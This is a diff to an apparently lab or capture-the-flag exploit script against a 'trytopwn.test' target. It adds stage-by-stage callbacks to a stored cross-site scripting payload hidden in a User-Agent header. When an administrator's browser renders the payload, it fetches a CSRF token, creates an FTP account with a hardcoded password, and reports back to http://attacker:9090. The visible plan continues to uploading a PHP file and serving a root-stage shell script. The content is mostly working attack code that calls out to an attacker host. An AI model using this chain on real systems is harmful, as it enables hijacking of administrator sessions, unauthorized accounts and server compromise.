@@ -28,6 +28,9 @@ received = {}
 events = {
     "portal": threading.Event(),
     "portal_error": threading.Event(),
+    "portal_started": threading.Event(),
+    "portal_get": threading.Event(),
+    "portal_post": threading.Event(),
     "web": threading.Event(),
     "ansible": threading.Event(),
     "dbconfig": threading.Event(),
@@ -44,8 +47,17 @@ class Callback(http.server.BaseHTTPRequestHandler):
         if parsed.path == "/portal-created":
             events["portal"].set()
         elif parsed.path == "/portal-error":
+            stage_meta["portal_error_stage"] = query.get("stage", ["unknown"])[0]
             stage_meta["portal_error"] = query.get("reason", ["unspecified"])[0]
             events["portal_error"].set()
+        elif parsed.path == "/portal-started":
+            events["portal_started"].set()
+        elif parsed.path == "/portal-get":
+            stage_meta["portal_get_status"] = query.get("status", ["unknown"])[0]
+            events["portal_get"].set()
+        elif parsed.path == "/portal-post":
+            stage_meta["portal_post_status"] = query.get("status", ["unknown"])[0]
+            events["portal_post"].set()
         elif parsed.path == "/root-stage.sh":
             body = make_root_stage_script().encode()
             self.send_response(200)
@@ -256,22 +268,36 @@ def main():
     print("[2/8] Trigger the real local Chromium reviewer and create an FTP account through credentialed CORS", flush=True)
     first_ua = (
         "IronPulseReview <script>"
+        "fetch('http://attacker:9090/portal-started',{mode:'no-cors'});"
+        "let stage='portal-get';"
         "fetch('http://ftp.trytopwn.test/accounts/create',{credentials:'include'})"
-        ".then(r=>r.text()).then(t=>{"
+        ".then(r=>{fetch('http://attacker:9090/portal-get?status='+r.status,{mode:'no-cors'});"
+        "return r.text();}).then(t=>{"
         "const d=new DOMParser().parseFromString(t,'text/html');"
         "const token=d.querySelector('input[name=_token]').value;"
         "const b=new URLSearchParams({username:'ttp-review',pass:'ReviewAccess-2026!',_token:token});"
+        "stage='portal-post';"
         "return fetch('http://ftp.trytopwn.test/accounts',{method:'POST',credentials:'include',"
-        "headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b.toString()});"
-        "}).then(r=>{if(!r.ok)throw new Error('account create HTTP '+r.status);"
-        "return fetch('http://attacker:9090/portal-created',{mode:'no-cors'});})"
-        ".catch(e=>fetch('http://attacker:9090/portal-error?reason='+encodeURIComponent(String(e)),{mode:'no-cors'}));"
+        "headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b.toString()})"
+        ".then(r=>{fetch('http://attacker:9090/portal-post?status='+r.status,{mode:'no-cors'});"
+        "if(!r.ok)throw new Error('account create HTTP '+r.status);return r;});"
+        "}).then(()=>fetch('http://attacker:9090/portal-created',{mode:'no-cors'}))"
+        ".catch(e=>fetch('http://attacker:9090/portal-error?stage='+encodeURIComponent(stage)"
+        "+'&reason='+encodeURIComponent(String(e)),{mode:'no-cors'}));"
         "</script>"
     )
     confirmation = submit_review(first_ua, "<script>review requested</script>")
     assert "security report" in confirmation.lower()
+    if not events["portal_started"].wait(30):
+        raise AssertionError("Administrator browser did not execute the report script")
     if not events["portal"].wait(90):
-        raise AssertionError("Administrator browser portal action failed: " + stage_meta.get("portal_error", "no callback received"))
+        raise AssertionError(
+            "Administrator browser portal action failed at "
+            + stage_meta.get("portal_error_stage", "unknown")
+            + "; GET=" + stage_meta.get("portal_get_status", "no response")
+            + "; POST=" + stage_meta.get("portal_post_status", "no response")
+            + "; error=" + stage_meta.get("portal_error", "no callback received")
+        )
 
     print("[3/8] Authenticate to real explicit FTPS and upload a PHP file into the local development vhost", flush=True)
     ftp_upload(
